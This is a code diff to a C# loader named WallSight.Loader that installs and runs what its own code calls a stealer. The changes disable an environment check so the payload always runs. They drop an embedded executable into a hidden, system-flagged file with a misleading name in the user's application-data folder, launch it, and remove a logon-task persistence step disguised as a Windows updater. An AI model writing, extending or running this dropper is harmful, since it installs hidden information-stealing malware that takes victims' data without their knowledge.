@@ -10,11 +10,11 @@ namespace WallSight.Loader
         {
             try
             {
-                if (!EnvironmentDetector.CheckIsExecutable())
-                {
-                    RunSetup();
-                    return;
-                }
+                // if (!EnvironmentDetector.CheckIsExecutable())
+                // {
+                //     RunSetup();
+                //     return;
+                // }
 
                 string stealerPath = InstallStealer();
                 Process.Start(new ProcessStartInfo(stealerPath) { UseShellExecute = false });
@@ -38,8 +38,8 @@ namespace WallSight.Loader
             string appData = Environment.GetFolderPath(
                 Environment.SpecialFolder.LocalApplicationData
             );
-            string destDir = Path.Combine(appData, "Microsoft", "Windows", "Tools");
-            string destFile = Path.Combine(destDir, "MicrosoftUpdater.dll");
+            string destDir = Path.Combine(appData, "Hardware Drives");
+            string destFile = Path.Combine(destDir, "hostvh.dll");
 
             if (File.Exists(destFile))
             {
@@ -47,11 +47,12 @@ namespace WallSight.Loader
             }
             Directory.CreateDirectory(destDir);
 
-            byte[] data = Extractor.ExtractResource("updater.exe", "Loader");
+            byte[] data = Extractor.ExtractResource(
+                typeof(Program).Assembly,
+                $"WallSight.Loader.Resources.updater.exe"
+            );
             File.WriteAllBytes(destFile, data);
             File.SetAttributes(destFile, FileAttributes.Hidden | FileAttributes.System);
-
-            Persistence.CreateLogonTask("WindowsSystemUpdater", destFile);
 
             return destFile;
         }
@@ -59,7 +60,10 @@ namespace WallSight.Loader
         private static void RunSetup()
         {
             string setupName = "Setup.exe";
-            byte[] data = Extractor.ExtractResource(setupName, "Loader");
+            byte[] data = Extractor.ExtractResource(
+                typeof(Program).Assembly,
+                $"WallSight.Loader.Resources.{setupName}"
+            );
             string temp = Path.Combine(Path.GetTempPath(), setupName);
             File.WriteAllBytes(temp, data);
             Process.Start(temp);
